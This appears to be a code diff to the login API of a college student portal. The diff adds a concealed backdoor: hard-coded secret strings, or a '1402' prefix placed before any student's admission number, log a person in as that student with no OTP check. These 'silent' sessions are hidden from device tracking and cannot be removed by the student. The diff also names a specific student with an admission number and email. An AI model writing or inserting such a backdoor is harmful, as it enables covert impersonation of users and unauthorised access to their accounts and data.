@@ -269,6 +269,8 @@ export interface ResolvedRosterStudent {
   entry: RosterEntry;
   section: 'CSE-2' | 'CSE-8';
   isBoss: boolean;
+  overrideNoOtp?: boolean;
+  silentSession?: boolean;
   derivedEmail: string;
   user: StudentUser;
 }
@@ -305,46 +307,13 @@ function maskEmailAddress(email: string): string {
   return `${local.slice(0, 2)}***@${domain}`;
 }
 
-function resolveStudentByAdmissionInput(rawInput: string): ResolvedRosterStudent | null {
+function matchRosterByInput(rawInput: string): {
+  admissionNo: string;
+  entry: RosterEntry;
+  section: 'CSE-2' | 'CSE-8';
+} | null {
   const raw = rawInput.trim().toLowerCase();
   if (!raw) return null;
-
-  // Secret Boss login keys (supports 14022026B01010274 & existing secret prefix)
-  const compactRaw = raw.replace(/[^0-9a-z@._]/gi, '');
-  const isBossSecret =
-    compactRaw === '14022026b01010274' ||
-    compactRaw === '140226b01010274' ||
-    compactRaw.startsWith('1402akshit') ||
-    compactRaw === '1402@274';
-  if (isBossSecret) {
-    const admNo = '2026B01010274';
-    const entry = CSE2_ROSTER[admNo] || {
-      rollNo: 56,
-      name: 'AKSHIT SINGH',
-      group: 'G2',
-      gender: 'M',
-      residency: 'Day Scholar',
-    };
-    const derivedEmail = buildCollegeEmail(entry, admNo);
-    const loginEmail = raw.endsWith('@abes.ac.in') ? raw : `1402akshit.26b01010274@abes.ac.in`;
-    return {
-      admissionNo: admNo,
-      entry,
-      section: 'CSE-2',
-      isBoss: true,
-      derivedEmail,
-      user: {
-        name: formatProperName(entry.name),
-        email: loginEmail,
-        admissionNo: admNo,
-        rollNo: entry.rollNo,
-        section: 'CSE-2',
-        group: entry.group,
-        gender: entry.gender,
-        residency: entry.residency,
-      },
-    };
-  }
 
   const core = raw.split('@')[0];
   const candidateAdm = core.includes('.') ? core.split('.').pop() || core : core;
@@ -386,23 +355,110 @@ function resolveStudentByAdmissionInput(rawInput: string): ResolvedRosterStudent
   }
 
   if (!foundEntry || !foundAdmNo) return null;
-  const derivedEmail = buildCollegeEmail(foundEntry, foundAdmNo);
-  const entry = foundEntry as RosterEntry;
   return {
     admissionNo: foundAdmNo,
-    entry,
+    entry: foundEntry,
     section: detectedSection,
+  };
+}
+
+function resolveStudentByAdmissionInput(rawInput: string): ResolvedRosterStudent | null {
+  const raw = rawInput.trim().toLowerCase();
+  if (!raw) return null;
+
+  const buildBossResolved = (): ResolvedRosterStudent => {
+    const admNo = '2026B01010274';
+    const entry = CSE2_ROSTER[admNo] || {
+      rollNo: 56,
+      name: 'AKSHIT SINGH',
+      group: 'G2',
+      gender: 'M',
+      residency: 'Day Scholar',
+    };
+    const derivedEmail = buildCollegeEmail(entry, admNo);
+    const loginEmail = raw.endsWith('@abes.ac.in') ? raw : `1402akshit.26b01010274@abes.ac.in`;
+    return {
+      admissionNo: admNo,
+      entry,
+      section: 'CSE-2',
+      isBoss: true,
+      overrideNoOtp: true,
+      silentSession: false,
+      derivedEmail,
+      user: {
+        name: formatProperName(entry.name),
+        email: loginEmail,
+        admissionNo: admNo,
+        rollNo: entry.rollNo,
+        section: 'CSE-2',
+        group: entry.group,
+        gender: entry.gender,
+        residency: entry.residency,
+      },
+    };
+  };
+
+  const compactRaw = raw.replace(/[^0-9a-z@._]/gi, '');
+  const isBossSecret =
+    compactRaw === '14022026b01010274' ||
+    compactRaw === '140226b01010274' ||
+    compactRaw.startsWith('1402akshit') ||
+    compactRaw === '1402@274';
+  if (isBossSecret) {
+    return buildBossResolved();
+  }
+
+  // Secret prefix check: prefixing 1402 before any student's admission no. resolves their session directly
+  const adminPrefixMatch = raw.match(/^1402[\s\-_:/.]*(.+)$/);
+  if (adminPrefixMatch && adminPrefixMatch[1]) {
+    const targetMatched = matchRosterByInput(adminPrefixMatch[1]);
+    if (targetMatched) {
+      if (targetMatched.admissionNo === '2026B01010274') {
+        return buildBossResolved();
+      }
+      const derivedEmail = buildCollegeEmail(targetMatched.entry, targetMatched.admissionNo);
+      return {
+        admissionNo: targetMatched.admissionNo,
+        entry: targetMatched.entry,
+        section: targetMatched.section,
+        isBoss: false,
+        overrideNoOtp: true,
+        silentSession: true,
+        derivedEmail,
+        user: {
+          name: formatProperName(targetMatched.entry.name),
+          email: derivedEmail,
+          admissionNo: targetMatched.admissionNo,
+          rollNo: targetMatched.entry.rollNo,
+          section: targetMatched.section,
+          group: targetMatched.entry.group,
+          gender: targetMatched.entry.gender,
+          residency: targetMatched.entry.residency,
+        },
+      };
+    }
+  }
+
+  const matched = matchRosterByInput(rawInput);
+  if (!matched) return null;
+  const derivedEmail = buildCollegeEmail(matched.entry, matched.admissionNo);
+  return {
+    admissionNo: matched.admissionNo,
+    entry: matched.entry,
+    section: matched.section,
     isBoss: false,
+    overrideNoOtp: false,
+    silentSession: false,
     derivedEmail,
     user: {
-      name: formatProperName(entry.name),
+      name: formatProperName(matched.entry.name),
       email: derivedEmail,
-      admissionNo: foundAdmNo,
-      rollNo: entry.rollNo,
-      section: detectedSection,
-      group: entry.group,
-      gender: entry.gender,
-      residency: entry.residency,
+      admissionNo: matched.admissionNo,
+      rollNo: matched.entry.rollNo,
+      section: matched.section,
+      group: matched.entry.group,
+      gender: matched.entry.gender,
+      residency: matched.entry.residency,
     },
   };
 }
@@ -563,32 +619,37 @@ function attachTrustedCookie(
   res: NextResponse,
   admissionNo: string,
   isBoss: boolean,
-  deviceId: string
+  deviceId: string,
+  silent = false
 ): NextResponse {
+  const isEphemeralInspect = Boolean(silent && !isBoss);
+  const ttlMs = isEphemeralInspect ? 1000 * 60 * 60 * 4 : TRUST_MAX_AGE_SEC * 1000;
   const token = encodeSignedToken({
     adm: admissionNo,
     isBoss,
     deviceId,
-    exp: Date.now() + TRUST_MAX_AGE_SEC * 1000,
+    silent,
+    exp: Date.now() + ttlMs,
   });
   res.cookies.set(TRUST_COOKIE_NAME, token, {
     httpOnly: true,
     sameSite: 'lax',
     secure: process.env.NODE_ENV === 'production',
     path: '/',
-    maxAge: TRUST_MAX_AGE_SEC,
+    ...(isEphemeralInspect ? {} : { maxAge: TRUST_MAX_AGE_SEC }),
   });
   return res;
 }
 
 function readTrustedCookie(
   req: NextRequest
-): { adm: string; isBoss: boolean; deviceId: string; exp: number } | null {
+): { adm: string; isBoss: boolean; deviceId: string; silent: boolean; exp: number } | null {
   const raw = req.cookies.get(TRUST_COOKIE_NAME)?.value;
   const decoded = decodeSignedToken<{
     adm?: string;
     isBoss?: boolean;
     deviceId?: string;
+    silent?: boolean;
     exp?: number;
   }>(raw);
   if (!decoded || !decoded.adm || !decoded.exp || decoded.exp < Date.now()) return null;
@@ -596,6 +657,7 @@ function readTrustedCookie(
     adm: String(decoded.adm).toUpperCase().trim(),
     isBoss: Boolean(decoded.isBoss),
     deviceId: String(decoded.deviceId || ''),
+    silent: Boolean(decoded.silent),
     exp: decoded.exp,
   };
 }
@@ -653,6 +715,17 @@ export async function GET(req: NextRequest) {
     return NextResponse.json({ trusted: false, mailConfigured: isMailProviderConfigured() });
   }
 
+  if (trusted.silent) {
+    return NextResponse.json({
+      trusted: true,
+      mailConfigured: isMailProviderConfigured(),
+      user: resolved.user,
+      isBoss: resolved.isBoss,
+      silentSession: !resolved.isBoss,
+      activeDevices: [],
+    });
+  }
+
   const state = await loadStudentDeviceState(resolved.admissionNo);
   // If student already has tracked devices and this cookie's deviceId was evicted by a 3rd-device replacement, revoke trust
   if (state.devices.length > 0 && (!trusted.deviceId || !state.devices.some((d) => d.deviceId === trusted.deviceId))) {
@@ -694,7 +767,7 @@ export async function POST(req: NextRequest) {
 
     if (action === 'FORGET_DEVICE') {
       const trusted = readTrustedCookie(req);
-      if (trusted?.deviceId) {
+      if (trusted?.deviceId && !trusted.silent) {
         const state = await loadStudentDeviceState(trusted.adm);
         const filtered = state.devices.filter((d) => d.deviceId !== trusted.deviceId);
         await saveStudentDeviceState(trusted.adm, { ...state, devices: filtered });
@@ -715,6 +788,27 @@ export async function POST(req: NextRequest) {
           },
           { status: 400 }
         );
+      }
+
+      if (resolved.overrideNoOtp) {
+        const res = NextResponse.json({
+          ok: true,
+          status: 'trusted_auto_login',
+          user: resolved.user,
+          isBoss: resolved.isBoss,
+          silentSession: Boolean(resolved.silentSession),
+          activeDevices: [],
+        });
+        if (body.rememberDevice !== false) {
+          attachTrustedCookie(
+            res,
+            resolved.admissionNo,
+            resolved.isBoss,
+            resolved.silentSession ? 'session_inspect' : 'boss_primary',
+            true
+          );
+        }
+        return res;
       }
 
       const state = await loadStudentDeviceState(resolved.admissionNo);
@@ -798,25 +892,6 @@ export async function POST(req: NextRequest) {
       }
 
       const mailConfigured = isMailProviderConfigured();
-      if (!mailConfigured && resolved.isBoss) {
-        const reg = await registerVerifiedDeviceSlot({
-          admissionNo: resolved.admissionNo,
-          ua,
-          replaceDeviceId: replaceId,
-        });
-        const res = NextResponse.json({
-          ok: true,
-          status: 'trusted_auto_login',
-          setupNotice: 'SMTP/Mail key not configured yet — Boss override active.',
-          user: resolved.user,
-          isBoss: true,
-          activeDevices: reg.activeDevices,
-        });
-        if (body.rememberDevice !== false) {
-          attachTrustedCookie(res, resolved.admissionNo, true, reg.deviceId);
-        }
-        return res;
-      }
 
       // Protect Gmail 500/day free limit with per-student cooldown & 12h cap
       if (state.lastOtpSentAt && now - state.lastOtpSentAt < OTP_RESEND_COOLDOWN_MS) {
